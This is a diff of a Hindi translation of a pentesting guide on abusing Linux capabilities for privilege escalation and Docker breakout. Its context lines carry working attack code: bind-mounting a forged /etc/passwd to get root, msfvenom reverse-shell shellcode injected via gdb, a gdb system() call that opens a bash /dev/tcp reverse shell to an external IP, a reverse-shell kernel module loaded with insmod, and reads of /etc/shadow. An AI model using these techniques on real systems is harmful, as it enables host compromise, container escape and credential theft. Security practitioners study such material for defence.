+**[`CAP_SYS_ADMIN`](https://man7.org/linux/man-pages/man7/capabilities.7.html)** एक अत्यंत शक्तिशाली Linux कैपेबिलिटी है, जिसे अक्सर इसके व्यापक **प्रशासनिक विशेषाधिकारों**, जैसे डिवाइस माउंट करने या कर्नेल सुविधाओं में बदलाव करने की क्षमता के कारण लगभग root-स्तर के बराबर माना जाता है। हालाँकि संपूर्ण सिस्टम का अनुकरण करने वाले कंटेनरों के लिए यह अनिवार्य है, **`CAP_SYS_ADMIN` गंभीर सुरक्षा चुनौतियाँ पैदा करता है**; विशेषकर कंटेनर वाले परिवेशों में, क्योंकि इससे विशेषाधिकार बढ़ने और सिस्टम से समझौता होने की आशंका रहती है। इसलिए, इसके उपयोग के लिए कड़े सुरक्षा आकलन और सावधानीपूर्वक प्रबंधन आवश्यक हैं, और हमले की सतह को कम करने तथा **न्यूनतम विशेषाधिकार के सिद्धांत** का पालन करने के लिए, ऐप्लिकेशन-विशिष्ट कंटेनरों में इस कैपेबिलिटी को हटाने को प्राथमिकता दी जानी चाहिए।<sup>[[14]](#references)</sup>
 
-Namespace pivots के लिए scope महत्वपूर्ण है: `setns()` target का owner user namespace के संदर्भ में `CAP_SYS_ADMIN` जाँचता है। किसी mount namespace में प्रवेश करने के लिए caller के user namespace में `CAP_SYS_CHROOT` भी आवश्यक है। इसलिए, केवल किसी private remapped user namespace के भीतर मौजूद capability initial host namespaces में मनमाने ढंग से प्रवेश की अनुमति नहीं देती।<sup>[[14]](#references)</sup>
+नेमस्पेस में जाने के मामलों में, दायरा महत्वपूर्ण है: `setns()` लक्ष्य के स्वामी यूज़र नेमस्पेस के संदर्भ में `CAP_SYS_ADMIN` की जाँच करता है। माउंट नेमस्पेस में प्रवेश करने के लिए कॉलर के यूज़र नेमस्पेस में `CAP_SYS_CHROOT` भी आवश्यक है। इसलिए, केवल निजी रीमैप किए गए यूज़र नेमस्पेस के भीतर मिली कैपेबिलिटी से शुरुआती होस्ट नेमस्पेस में मनमाने ढंग से प्रवेश की अनुमति नहीं मिलती।<sup>[[14]](#references)</sup>
 
-**binary के साथ उदाहरण**
+**बाइनरी के साथ उदाहरण**
 
 ```bash
 getcap -r / 2>/dev/null
 /usr/bin/python2.7 = cap_sys_admin+ep
 ```
 
-Python का उपयोग करके, आप संशोधित _passwd_ फ़ाइल को असली _passwd_ फ़ाइल के ऊपर mount कर सकते हैं:
+Python का उपयोग करके, आप संशोधित _passwd_ फ़ाइल को असली _passwd_ फ़ाइल के ऊपर माउंट कर सकते हैं:
 
 ```bash
 cp /etc/passwd ./ #Create a copy of the passwd file
@@ -390,7 +390,7 @@ openssl passwd -1 -salt abc password #Get hash of "password"
 vim ./passwd #Change roots passwords of the fake passwd file
 ```
 
-और अंत में संशोधित `passwd` फ़ाइल को `/etc/passwd` पर **mount** करें:
+और अंत में, संशोधित `passwd` फ़ाइल को `/etc/passwd` पर **माउंट** करें:
 
 ```python
 from ctypes import *
@@ -405,11 +405,11 @@ mountflags = MS_BIND
 libc.mount(source, target, filesystemtype, mountflags, options)
 ```
 
-और आप "password" पासवर्ड का उपयोग करके **root के रूप में `su`** कर पाएँगे।
+और पासवर्ड "password" का उपयोग करके **root के रूप में `su` कर पाएँगे**।
 
-**पर्यावरण के साथ उदाहरण (Docker breakout)**
+**परिवेश के साथ उदाहरण (Docker ब्रेकआउट)**
 
-आप docker container के अंदर सक्षम capabilities को इस तरह जाँच सकते हैं:
+आप Docker कंटेनर के भीतर सक्षम कैपेबिलिटी इस कमांड से जाँच सकते हैं:
 
 ```
 capsh --print
@@ -424,11 +424,11 @@ gid=0(root)
 groups=0(root)
 ```
 
-पिछले आउटपुट में आप देख सकते हैं कि SYS_ADMIN capability enabled है।<sup>[[14]](#references)</sup>
+पिछले आउटपुट में आप देख सकते हैं कि SYS_ADMIN क्षमता सक्षम है।<sup>[[14]](#references)</sup>
 
-- **Mount**
+- **माउंट**
 
-उपयुक्त device और namespace access के साथ, इससे Docker container को **host disk mount करने और उसकी सामग्री तक पहुँचने** की अनुमति मिल सकती है। Device node को किसी वास्तविक host device को दर्शाना चाहिए, device cgroup को इसकी अनुमति देनी चाहिए, और block-based filesystem को mount करने के लिए initial user namespace में `CAP_SYS_ADMIN` होना आवश्यक है।<sup>[[14]](#references)</sup>
+उपयुक्त डिवाइस और नेमस्पेस तक पहुँच होने पर, इससे Docker कंटेनर **होस्ट डिस्क को माउंट करके उसकी सामग्री तक पहुँच** सकता है। डिवाइस नोड किसी वास्तविक होस्ट डिवाइस का होना चाहिए, डिवाइस cgroup को इसकी अनुमति देनी चाहिए, और ब्लॉक-आधारित फ़ाइल सिस्टम को माउंट करने के लिए शुरुआती यूज़र नेमस्पेस में `CAP_SYS_ADMIN` आवश्यक है।<sup>[[14]](#references)</sup>
 
 ```bash
 lsblk -o NAME,PATH,TYPE,SIZE,FSTYPE,MOUNTPOINTS
@@ -439,10 +439,10 @@ cat /mnt/host/etc/hostname
 umount /mnt/host
 ```
 
-- **पूर्ण access**
+- **पूर्ण पहुँच**
 
-पिछले तरीके में हम host disk को access करने में सफल रहे।\
-अगर host पर **ssh** server चल रहा है, तो आप **mounted disk के अंदर एक user बना सकते हैं** और SSH के ज़रिए उसे access कर सकते हैं।<sup>[[14]](#references)</sup>
+पिछली विधि में हम होस्ट डिस्क तक पहुँचने में सफल रहे।\
+यदि होस्ट पर **ssh** सर्वर चल रहा है, तो आप **माउंट की गई डिस्क के अंदर एक उपयोगकर्ता बना** सकते हैं और SSH के ज़रिए उस तक पहुँच सकते हैं।<sup>[[14]](#references)</sup>
 
 ```bash
 #Like in the example before, the first step is to mount the docker host disk
@@ -458,15 +458,15 @@ chroot /mnt/host adduser john
 ssh john@172.17.0.1 -p 2222
 ```
 
-`/mnt/host` के तहत सीधे पढ़ना और लिखना पहले से ही host-filesystem access है। अंतिम `chroot` केवल pathname की सुविधा देता है और इसके लिए `CAP_SYS_CHROOT` भी आवश्यक है; यही वह चरण नहीं है जो escape संभव बनाता है।
+`/mnt/host` के अंतर्गत सीधे पढ़ना और लिखना पहले से ही होस्ट फ़ाइल सिस्टम तक पहुँच है। अंतिम `chroot` केवल पाथनेम को सुविधाजनक बनाता है और इसके लिए अतिरिक्त रूप से `CAP_SYS_CHROOT` की आवश्यकता होती है; यही वह चरण नहीं है जो कंटेनर से बाहर निकलने की सुविधा देता है।
 
 ## CAP_SYS_PTRACE
 
-`CAP_SYS_PTRACE` के साथ कोई process अपने PID namespace में दिखाई देने वाले अन्य processes को trace और inspect कर सकता है। Docker container से host processes को target करने के लिए, `--pid=host` के साथ host PID namespace साझा करें (या ऐसे namespace में शामिल हों जिसमें target मौजूद हो)।<sup>[[14]](#references)[[20]](#references)</sup>
+`CAP_SYS_PTRACE` के साथ, कोई प्रक्रिया अपने PID नेमस्पेस में दिखाई देने वाली अन्य प्रक्रियाओं का पता लगा सकती है और उनका निरीक्षण कर सकती है। Docker कंटेनर से होस्ट प्रक्रियाओं को लक्षित करने के लिए, होस्ट PID नेमस्पेस को `--pid=host` के साथ साझा करें (या उस नेमस्पेस में शामिल हों जिसमें लक्ष्य मौजूद है)।<sup>[[14]](#references)[[20]](#references)</sup>
 
-**[`CAP_SYS_PTRACE`](https://man7.org/linux/man-pages/man7/capabilities.7.html)**, `ptrace(2)` और `process_vm_readv(2)` तथा `process_vm_writev(2)` जैसी cross-memory attach calls द्वारा दी जाने वाली debugging और system call tracing सुविधाओं का उपयोग करने की क्षमता देता है। निदान और monitoring के लिए शक्तिशाली होने के बावजूद, यदि `CAP_SYS_PTRACE` को `ptrace(2)` पर seccomp filter जैसे प्रतिबंधात्मक उपायों के बिना सक्षम किया जाए, तो यह system security को गंभीर रूप से कमजोर कर सकता है। विशेष रूप से, इसका उपयोग अन्य security restrictions को दरकिनार करने के लिए किया जा सकता है, खासकर seccomp द्वारा लागू प्रतिबंधों को, जैसा कि [इस जैसे proof of concept (PoC)](https://gist.github.com/thejh/8346f47e359adecd1d53) में दिखाया गया है।<sup>[[10]](#references)</sup>
+**[`CAP_SYS_PTRACE`](https://man7.org/linux/man-pages/man7/capabilities.7.html)** `ptrace(2)` द्वारा प्रदान की जाने वाली डिबगिंग और सिस्टम कॉल ट्रेसिंग सुविधाओं, तथा `process_vm_readv(2)` और `process_vm_writev(2)` जैसी क्रॉस-मेमोरी अटैच कॉल का उपयोग करने की क्षमता देता है। हालाँकि यह निदान और निगरानी के लिए उपयोगी है, लेकिन यदि `CAP_SYS_PTRACE` को `ptrace(2)` पर seccomp फ़िल्टर जैसे प्रतिबंधात्मक उपायों के बिना सक्षम किया जाए, तो यह सिस्टम की सुरक्षा को गंभीर रूप से कमज़ोर कर सकता है। विशेष रूप से, इसका इस्तेमाल अन्य सुरक्षा प्रतिबंधों को दरकिनार करने के लिए किया जा सकता है—खास तौर पर seccomp द्वारा लगाए गए प्रतिबंधों को—जैसा कि [इस जैसे अवधारणा-प्रमाण (PoC)](https://gist.github.com/thejh/8346f47e359adecd1d53) से दिखाया गया है।<sup>[[10]](#references)</sup>
 
-**binary के साथ उदाहरण (python)**
+**बाइनरी के साथ उदाहरण (python)**
 
 ```bash
 getcap -r / 2>/dev/null
@@ -562,15 +562,15 @@ libc.ptrace(PTRACE_DETACH, pid, None, None)
 
 **बाइनरी के साथ उदाहरण (gdb)**
 
-`gdb` में `ptrace` क्षमता:
+`gdb` जिसमें `ptrace` की क्षमता है:
 
 ```
 /usr/bin/gdb = cap_sys_ptrace+ep
 ```
 
-debugger पर capability केवल जांच का सुराग है। जाँचें कि क्या मौजूदा process उस सटीक file को execute कर सकता है (group और ACL permissions सहित), execution के बाद `CAP_SYS_PTRACE` effective है या नहीं, और क्या अधिक privileges वाला target उसी PID namespace में दिखाई देता है और उससे attach किया जा सकता है। `no_new_privs`, `nosuid` mount, capability bounding set, Yama, seccomp या कोई LSM नतीजे को बदल सकता है। [`capabilities(7)`](https://man7.org/linux/man-pages/man7/capabilities.7.html) और [kernel का Yama documentation](https://docs.kernel.org/admin-guide/LSM/Yama.html) देखें। किसी target से attach हुए बिना file और process metadata enumerate करें।
+डिबगर पर क्षमता होना केवल समीक्षा के लिए एक संकेत है। जाँचें कि क्या मौजूदा प्रक्रिया उस सटीक फ़ाइल को चला सकती है (समूह और ACL अनुमतियों सहित), और क्या निष्पादन के बाद `CAP_SYS_PTRACE` प्रभावी है, और क्या उच्च विशेषाधिकार वाला लक्ष्य उसी PID नेमस्पेस में दिखाई देता है और उससे अटैच किया जा सकता है। `no_new_privs`, `nosuid` माउंट, क्षमता-बाउंडिंग सेट, Yama, seccomp या LSM नतीजे को बदल सकते हैं। [`capabilities(7)`](https://man7.org/linux/man-pages/man7/capabilities.7.html) और [कर्नेल के Yama दस्तावेज़](https://docs.kernel.org/admin-guide/LSM/Yama.html) देखें। किसी लक्ष्य से अटैच हुए बिना फ़ाइल और प्रक्रिया का मेटाडेटा सूचीबद्ध करें।
 
-gdb के जरिए memory में inject करने के लिए msfvenom से shellcode बनाएं
+gdb के ज़रिए मेमोरी में इंजेक्ट करने के लिए msfvenom से शेलकोड बनाएँ
 
 ```python
 # msfvenom -p linux/x64/shell_reverse_tcp LHOST=10.10.14.11 LPORT=9001 -f py -o revshell.py
@@ -596,7 +596,7 @@ for i in range(0, len(buf), 8):
 	print(f"set {{long}}($rip+{i}) = {chunks}")
 ```
 
-root process को gdb से debug करें और पहले से जनरेट की गई gdb lines को copy-paste करें:
+gdb से रूट प्रक्रिया को डिबग करें और पहले जनरेट की गई gdb पंक्तियों को कॉपी-पेस्ट करें:
 
 ```bash
 # Let's write the commands to a file
@@ -621,9 +621,9 @@ process 207009 is executing new program: /usr/bin/dash
 [...]
 ```
 
-**environment के साथ उदाहरण (Docker breakout) - gdb का एक और दुरुपयोग**
+**एनवायरनमेंट के साथ उदाहरण (Docker से बाहर निकलना) - gdb का एक और दुरुपयोग**
 
-अगर **GDB** इंस्टॉल है (या आप इसे `apk add gdb` या `apt install gdb` से इंस्टॉल कर सकते हैं), तो आप **दिखाई देने वाली host process को debug** करके उससे `system` function call करवा सकते हैं। इसके लिए target के user namespace में effective `CAP_SYS_PTRACE` और host PID visibility ज़रूरी है; `CAP_SYS_ADMIN` की **ज़रूरत नहीं** है। फिर भी Yama, non-dumpable state, seccomp और LSM policy attach को रोक सकते हैं।
+यदि **GDB** इंस्टॉल है (या आप इसे उदाहरण के लिए `apk add gdb` या `apt install gdb` से इंस्टॉल कर सकते हैं), तो आप **दिखाई देने वाली होस्ट प्रक्रिया को डिबग** कर सकते हैं और उससे `system` फ़ंक्शन कॉल करवा सकते हैं। इसके लिए लक्ष्य के यूज़र नेमस्पेस में प्रभावी `CAP_SYS_PTRACE` और होस्ट PID की दृश्यता आवश्यक है; इसके लिए **नहीं** `CAP_SYS_ADMIN` की आवश्यकता। Yama, नॉन-डंपेबल स्थिति, seccomp और LSM नीति फिर भी अटैच होने से रोक सकते हैं।
 
 ```bash
 gdb -p 1234
@@ -632,14 +632,14 @@ gdb -p 1234
 (gdb) call (void)system("bash -c 'bash -i >& /dev/tcp/192.168.115.135/5656 0>&1'")
 ```
 
-आप निष्पादित कमांड का आउटपुट नहीं देख पाएँगे, लेकिन वह उस process द्वारा निष्पादित होगी (इसलिए rev shell प्राप्त करें)।
+आप कमांड के निष्पादन का आउटपुट नहीं देख पाएँगे, लेकिन वह उस प्रोसेस द्वारा निष्पादित होगी (इसलिए रिवर्स शेल प्राप्त करें)।
 
 > [!WARNING]
-> यदि आपको "No symbol "system" in current context." त्रुटि मिलती है, तो gdb के माध्यम से किसी program में shellcode लोड करने वाला पिछला उदाहरण देखें।
+> यदि आपको त्रुटि "वर्तमान संदर्भ में "system" प्रतीक नहीं है।" मिले, तो gdb के माध्यम से किसी प्रोग्राम में शेलकोड लोड करने वाले पिछले उदाहरण को देखें।
 
-**environment के साथ उदाहरण (Docker breakout) - Shellcode Injection**
+**एनवायरनमेंट वाला उदाहरण (Docker ब्रेकआउट) - शेलकोड इंजेक्शन**
 
-आप Docker container के अंदर enabled capabilities को इस तरह जाँच सकते हैं:
+आप Docker कंटेनर के अंदर सक्षम क्षमताएँ इस कमांड से देख सकते हैं:
 
 ```bash
 capsh --print
@@ -654,43 +654,43 @@ gid=0(root)
 groups=0(root
 ```
 
-**host** में चल रहे **processes** की सूची `ps -eaf`
+**प्रोसेस** की सूची बनाएँ जो **होस्ट** पर चल रही हैं `ps -eaf`
 
-1. **architecture** पता करें `uname -m`
-2. उस architecture के लिए **shellcode** खोजें ([https://www.exploit-db.com/exploits/41128](https://www.exploit-db.com/exploits/41128))
-3. किसी process की memory में **shellcode** **inject** करने के लिए **program** खोजें ([https://github.com/0x00pf/0x00sec_code/blob/master/mem_inject/infect.c](https://github.com/0x00pf/0x00sec_code/blob/master/mem_inject/infect.c))
-4. program में **shellcode** को **modify** करें और उसे **compile** करें `gcc inject.c -o inject`
-5. इसे **inject** करें और अपना **shell** प्राप्त करें: `./inject 299; nc 172.17.0.1 5600`
+1. **आर्किटेक्चर** प्राप्त करें `uname -m`
+2. आर्किटेक्चर के लिए **शेलकोड** खोजें ([https://www.exploit-db.com/exploits/41128](https://www.exploit-db.com/exploits/41128))
+3. किसी प्रोसेस की मेमोरी में **शेलकोड** **इंजेक्ट** करने के लिए **प्रोग्राम** खोजें ([https://github.com/0x00pf/0x00sec_code/blob/master/mem_inject/infect.c](https://github.com/0x00pf/0x00sec_code/blob/master/mem_inject/infect.c))
+4. प्रोग्राम में मौजूद **शेलकोड** को **बदलें** और इसे **कंपाइल** करें `gcc inject.c -o inject`
+5. इसे **इंजेक्ट** करें और अपना **शेल** प्राप्त करें: `./inject 299; nc 172.17.0.1 5600`
 
 ## CAP_SYS_MODULE
 
-**[`CAP_SYS_MODULE`](https://man7.org/linux/man-pages/man7/capabilities.7.html)** किसी process को **kernel modules को load और unload करने (`init_module(2)`, `finit_module(2)` और `delete_module(2)` system calls)** की अनुमति देता है, जिससे kernel के मुख्य operations तक सीधी पहुँच मिलती है। इस capability से गंभीर security risks पैदा होते हैं, क्योंकि module load करने से kernel का व्यवहार बदला जा सकता है और isolation boundaries को निष्प्रभावी किया जा सकता है।<sup>[[6]](#references)[[14]](#references)</sup>
-एक सामान्य rootful Linux container में, यह **shared host kernel** को target करता है और इसलिए सीधे breakout का रास्ता बनता है। यह capability initial user namespace में effective होनी चाहिए, क्योंकि modules load करने की प्रक्रिया namespaced नहीं है। gVisor, Kata या Hyper-V जैसे userspace-kernel या VM-isolated runtime से यह बदल जाता है कि किस kernel boundary तक पहुँचा जा सकता है। फिर भी, `modules_disabled`, kernel lockdown, signature enforcement, seccomp या किसी LSM द्वारा modules को load करने से रोका जा सकता है।<sup>[[14]](#references)</sup>
+**[`CAP_SYS_MODULE`](https://man7.org/linux/man-pages/man7/capabilities.7.html)** किसी प्रोसेस को **कर्नेल मॉड्यूल लोड और अनलोड (`init_module(2)`, `finit_module(2)` और `delete_module(2)` सिस्टम कॉल)** करने की शक्ति देता है, जिससे कर्नेल के मुख्य कार्यों तक सीधी पहुँच मिलती है। यह क्षमता गंभीर सुरक्षा जोखिम पैदा करती है, क्योंकि मॉड्यूल लोड करने से कर्नेल का व्यवहार बदला जा सकता है और आइसोलेशन की सीमाएँ टूट सकती हैं।<sup>[[6]](#references)[[14]](#references)</sup>
+सामान्य रूटफुल Linux कंटेनर में, यह **साझा होस्ट कर्नेल** को लक्ष्य बनाता है और इसलिए सीधे ब्रेकआउट का कारण बनता है। यह क्षमता शुरुआती यूज़र नेमस्पेस में प्रभावी होनी चाहिए, क्योंकि मॉड्यूल लोड करना नेमस्पेस के अनुसार अलग नहीं होता। gVisor, Kata या Hyper-V जैसे यूज़रस्पेस-कर्नेल या VM-आइसोलेटेड रनटाइम से यह बदल जाता है कि किस कर्नेल सीमा तक पहुँचा जा सकता है। मॉड्यूल लोड करना फिर भी `modules_disabled`, कर्नेल लॉकडाउन, हस्ताक्षर प्रवर्तन, seccomp या LSM द्वारा रोका जा सकता है।<sup>[[14]](#references)</sup>
 
-**binary के साथ उदाहरण**
+**बाइनरी वाला उदाहरण**
 
-निम्नलिखित उदाहरण में binary **`python`** के पास यह capability है।
+अगले उदाहरण में बाइनरी **`python`** के पास यह क्षमता है।
 
 ```bash
 getcap -r / 2>/dev/null
 /usr/bin/python2.7 = cap_sys_module+ep
 ```
 
-डिफ़ॉल्ट रूप से, **`modprobe`** कमांड dependency list और map files को **`/lib/modules/$(uname -r)`** डायरेक्टरी में जाँचता है।\
-इसका दुरुपयोग करने के लिए, एक fake **lib/modules** फ़ोल्डर बनाएँ:
+डिफ़ॉल्ट रूप से, **`modprobe`** कमांड **`/lib/modules/$(uname -r)`** डायरेक्टरी में निर्भरता सूची और मैप फ़ाइलें जाँचती है।\
+इसका दुरुपयोग करने के लिए, आइए एक नकली **lib/modules** फ़ोल्डर बनाएँ:
 
 ```bash
 mkdir lib/modules -p
 cp -a /lib/modules/5.0.0-20-generic/ lib/modules/$(uname -r)
 ```
 
-फिर **नीचे दिए गए 2 उदाहरणों में से किसी kernel module को compile करके इस फ़ोल्डर में copy करें:**
+फिर **कर्नेल मॉड्यूल कंपाइल करें (नीचे 2 उदाहरण मिलेंगे) और उसे इस फ़ोल्डर में कॉपी करें** :
 
 ```bash
 cp reverse-shell.ko lib/modules/$(uname -r)/
 ```
 
-अंत में, इस kernel module को load करने के लिए आवश्यक python code चलाएँ:
+अंत में, इस कर्नेल मॉड्यूल को लोड करने के लिए आवश्यक python कोड चलाएँ:
 
 ```python
 import kmod
@@ -699,20 +699,20 @@ km.set_mod_dir("/path/to/fake/lib/modules/5.0.0-20-generic/")
 km.modprobe("reverse-shell")
 ```
 
-**binary के साथ उदाहरण 2**
+**बाइनरी वाला उदाहरण 2**
 
-निम्नलिखित उदाहरण में binary **`kmod`** में यह capability है।
+अगले उदाहरण में बाइनरी **`kmod`** के पास यह क्षमता है।
 
 ```bash
 getcap -r / 2>/dev/null
 /bin/kmod = cap_sys_module+ep
 ```
 
-जिसका मतलब है कि kernel module insert करने के लिए **`insmod`** command का इस्तेमाल किया जा सकता है। इस privilege का दुरुपयोग करके **reverse shell** पाने के लिए नीचे दिए गए उदाहरण का पालन करें।
+जिसका अर्थ है कि कर्नेल मॉड्यूल डालने के लिए **`insmod`** कमांड का उपयोग किया जा सकता है। इस विशेषाधिकार का दुरुपयोग करके **रिवर्स शेल** पाने के लिए नीचे दिया गया उदाहरण अपनाएँ।
 
-**environment के साथ उदाहरण (Docker breakout)**
+**पर्यावरण सहित उदाहरण (Docker ब्रेकआउट)**
 
-आप docker container के अंदर enabled capabilities को इस command से check कर सकते हैं:
+आप निम्न कमांड का उपयोग करके Docker कंटेनर के भीतर सक्षम क्षमताएँ जाँच सकते हैं:
 
 ```bash
 capsh --print
@@ -727,9 +727,9 @@ gid=0(root)
 groups=0(root)
 ```
 
-पिछले आउटपुट में आप देख सकते हैं कि **SYS_MODULE** capability enabled है।<sup>[[14]](#references)</sup>
+पिछले आउटपुट में आप देख सकते हैं कि **SYS_MODULE** क्षमता सक्षम है।<sup>[[14]](#references)</sup>
 
-एक **kernel module** **बनाएँ** जो reverse shell execute करेगा, और इसे **compile** करने के लिए **Makefile** बनाएँ:
+ऐसा **कर्नेल मॉड्यूल** **बनाएँ** जो रिवर्स शेल चलाएगा, और उसे **कंपाइल** करने के लिए **Makefile** बनाएँ:
 
 ```c:reverse-shell.c
 #include <linux/kmod.h>
@@ -768,7 +768,7 @@ clean:
 > [!WARNING]
 > Makefile में हर make शब्द से पहले का खाली अक्षर **स्पेस नहीं, टैब होना चाहिए**!
 
-इसे compile करने के लिए `make` चलाएँ।
+इसे कंपाइल करने के लिए `make` चलाएँ।
 
 ```bash
 Make[1]: *** /lib/modules/5.10.0-kali7-amd64/build: No such file or directory.  Stop.
@@ -777,7 +777,7 @@ sudo apt update
 sudo apt full-upgrade
 ```
 
-अंत में, एक shell के अंदर `nc` शुरू करें और किसी दूसरे shell से **module लोड करें**; इससे nc process में shell capture हो जाएगी:
+अंत में, एक शेल के भीतर `nc` शुरू करें और दूसरे शेल से **मॉड्यूल लोड करें** ; इससे nc प्रक्रिया में आपको शेल मिल जाएगा:
 
 ```bash
 #Shell 1
@@ -787,20 +787,20 @@ nc -lvnp 4444
 insmod reverse-shell.ko #Launch the reverse shell
 ```
 
-**इस technique का code "Abusing SYS_MODULE Capability" की laboratory से कॉपी किया गया था** [**https://www.pentesteracademy.com/**](https://www.pentesteracademy.com).<sup>[[1]](#references)</sup>
+**इस तकनीक का कोड "Abusing SYS_MODULE Capability" प्रयोगशाला से कॉपी किया गया था** [**https://www.pentesteracademy.com/**](https://www.pentesteracademy.com)।<sup>[[1]](#references)</sup>
 
-इस technique का एक और उदाहरण [https://www.cyberark.com/resources/threat-research-blog/how-i-hacked-play-with-docker-and-remotely-ran-code-on-the-host](https://www.cyberark.com/resources/threat-research-blog/how-i-hacked-play-with-docker-and-remotely-ran-code-on-the-host) पर मिल सकता है।
+इस तकनीक का एक और उदाहरण [https://www.cyberark.com/resources/threat-research-blog/how-i-hacked-play-with-docker-and-remotely-ran-code-on-the-host](https://www.cyberark.com/resources/threat-research-blog/how-i-hacked-play-with-docker-and-remotely-ran-code-on-the-host) में मिल सकता है
 
 ## CAP_DAC_READ_SEARCH
 
-[**CAP_DAC_READ_SEARCH**](https://man7.org/linux/man-pages/man7/capabilities.7.html) किसी process को **files पढ़ने और directories पढ़ने तथा execute करने की permissions को bypass करने** की अनुमति देता है। यह `open_by_handle_at(2)` को भी authorize करता है, जो उसी mounted filesystem के mount file descriptor के सापेक्ष एक valid file handle को समझता है। यह process के mount namespace के बाहर मौजूद हर file को अपने-आप उपलब्ध नहीं कराता। File-handle breakout के लिए host से संबंधित filesystem reference, valid या खोजे जा सकने वाले handles, compatible filesystem और storage layout, तथा runtime या LSM की ओर से कोई रोक न होना भी ज़रूरी है। प्रभावित layouts में ऐतिहासिक Docker "Shocker" technique ने ऐसा combination दिखाया था, जिसका विश्लेषण [यहाँ](https://medium.com/@fun_cuddles/docker-breakout-exploit-analysis-a274fff0e6b3) किया गया है।<sup>[[12]](#references)[[13]](#references)[[14]](#references)</sup>
-**इसका मतलब है कि आप file पढ़ने की permission checks और directory पढ़ने/execute करने की permission checks को bypass कर सकते हैं**।<sup>[[14]](#references)</sup>
+[**CAP_DAC_READ_SEARCH**](https://man7.org/linux/man-pages/man7/capabilities.7.html) किसी प्रक्रिया को **फ़ाइलें पढ़ने और डायरेक्टरी पढ़ने व चलाने की अनुमतियों को दरकिनार** करने देता है। यह `open_by_handle_at(2)` की भी अनुमति देता है, जो उसी माउंट किए गए फ़ाइल सिस्टम के माउंट फ़ाइल डिस्क्रिप्टर के सापेक्ष किसी वैध फ़ाइल हैंडल की व्याख्या करता है। यह प्रक्रिया के माउंट नेमस्पेस के बाहर की हर फ़ाइल को अपने-आप उजागर नहीं करता। फ़ाइल-हैंडल के ज़रिए ब्रेकआउट के लिए इसके अतिरिक्त होस्ट से संबंधित फ़ाइल सिस्टम संदर्भ, वैध या खोजे जा सकने वाले हैंडल, अनुकूल फ़ाइल सिस्टम और स्टोरेज लेआउट, तथा रनटाइम या LSM की कोई रोक न होना भी ज़रूरी है। Docker की ऐतिहासिक "Shocker" तकनीक ने प्रभावित लेआउट में ऐसा संयोजन दिखाया था, जैसा कि [यहाँ](https://medium.com/@fun_cuddles/docker-breakout-exploit-analysis-a274fff0e6b3) विश्लेषित किया गया है।<sup>[[12]](#references)[[13]](#references)[[14]](#references)</sup>
+**इसका अर्थ है कि आप फ़ाइल पढ़ने की अनुमति की जाँच और डायरेक्टरी पढ़ने/चलाने की अनुमति की जाँच को दरकिनार कर सकते हैं**।<sup>[[14]](#references)</sup>
 
-इस capability वाले **custom executable** के लिए, जाँचें कि यह क्या पढ़ता है और अपने caller को क्या लौटाता है। ऐसा file-scanning helper, जो caller द्वारा चुने गए protected pathname और prefix length को स्वीकार करता है, फिर उस prefix का पूरा digest दिखाता है, file-read oracle की तरह काम कर सकता है: पहले `n-1` bytes हासिल करने के बाद, हर संभावित अगले byte के लिए candidate digests की तुलना length `n` के लिए helper के digest से करें। यह किसी cryptographic collision या खास तौर पर MD5 खोजने पर निर्भर नहीं करता; यह बार-बार चुनी गई length के साथ query करने और visible, deterministic digests पर निर्भर करता है। बिना prefix control वाला whole-file digest ऐसा रास्ता साबित नहीं करता। पुष्टि करें कि caller helper execute कर सकता है, उसकी file capability effective हो जाती है, चुना हुआ path उसके mount namespace में accessible है, और input/output behavior वास्तव में मौजूद है। Passive enumeration के दौरान जाँच करने के लिए किसी अज्ञात privileged helper को न चलाएँ।
+इस क्षमता वाले **कस्टम एक्ज़ीक्यूटेबल** के लिए, जाँचें कि वह क्या पढ़ता है और अपने कॉलर को क्या लौटाता है। ऐसा फ़ाइल-स्कैनिंग सहायक, जो कॉलर द्वारा चुना गया संरक्षित पाथनेम और प्रीफ़िक्स की लंबाई स्वीकार करता है, फिर उस प्रीफ़िक्स का पूरा डाइजेस्ट उजागर करता है, फ़ाइल-पठन ऑरेकल की तरह काम कर सकता है: पहले `n-1` बाइट पुनर्प्राप्त करने के बाद, हर संभावित अगली बाइट के लिए उम्मीदवार डाइजेस्ट की तुलना लंबाई `n` के लिए सहायक द्वारा दिए गए डाइजेस्ट से करें। यह किसी क्रिप्टोग्राफ़िक टकराव को खोजने या विशेष रूप से MD5 पर निर्भर नहीं करता; यह चुनी हुई लंबाइयों के साथ बार-बार की गई क्वेरी और दिखाई देने वाले, नियतात्मक डाइजेस्ट पर निर्भर करता है। प्रीफ़िक्स नियंत्रित किए बिना पूरी फ़ाइल का डाइजेस्ट उसी तरीके को संभव नहीं बनाता। पुष्टि करें कि कॉलर सहायक को चला सकता है, उसकी फ़ाइल क्षमता प्रभावी हो जाती है, चुना हुआ पाथ उसके माउंट नेमस्पेस में पहुँच योग्य है और इनपुट/आउटपुट का व्यवहार वास्तव में मौजूद है। निष्क्रिय गणना के दौरान केवल यह जाँचने के लिए कोई अज्ञात विशेषाधिकार-युक्त सहायक न चलाएँ।
 
-**Binary का उदाहरण**
+**बाइनरी सहित उदाहरण**
 
-यह binary अपने namespaces में accessible files पढ़ सकता है। इसलिए, अगर `tar` जैसी किसी file में यह capability है, तो यह shadow file पढ़ सकता है:
+बाइनरी उन फ़ाइलों को पढ़ सकती है जो उसके नेमस्पेस में सुलभ हैं। इसलिए, यदि `tar` जैसी किसी फ़ाइल में यह क्षमता हो, तो वह शैडो फ़ाइल पढ़ सकती है:
 
 ```bash
 cd /etc
@@ -811,7 +811,7 @@ tar -cxf shadow.tar.gz
 
 **binary2 के साथ उदाहरण**
 
-इस मामले में मान लें कि **`python`** binary में यह capability है। root फ़ाइलों की सूची देखने के लिए आप यह कर सकते हैं:
+इस मामले में मान लें कि **`python`** बाइनरी में यह क्षमता है। रूट फ़ाइलों की सूची देखने के लिए आप यह कर सकते हैं:
 
 ```python
 import os
@@ -820,7 +820,7 @@ for r, d, f in os.walk('/root'):
         print(filename)
 ```
 
-और किसी फ़ाइल को पढ़ने के लिए आप यह कर सकते हैं:
+और फ़ाइल पढ़ने के लिए आप यह कर सकते हैं:
 
 ```python
 print(open("/etc/shadow", "r").read())
@@ -828,7 +828,7 @@ print(open("/etc/shadow", "r").read())
 
 **पर्यावरण में उदाहरण (Docker breakout)**
 
-आप `capsh --print` का उपयोग करके Docker container में enabled capabilities देख सकते हैं।<sup>[[14]](#references)[[26]](#references)</sup>
+आप `capsh --print` का उपयोग करके Docker कंटेनर के भीतर सक्षम क्षमताएँ जाँच सकते हैं।<sup>[[14]](#references)[[26]](#references)</sup>
 
 ```
 capsh --print
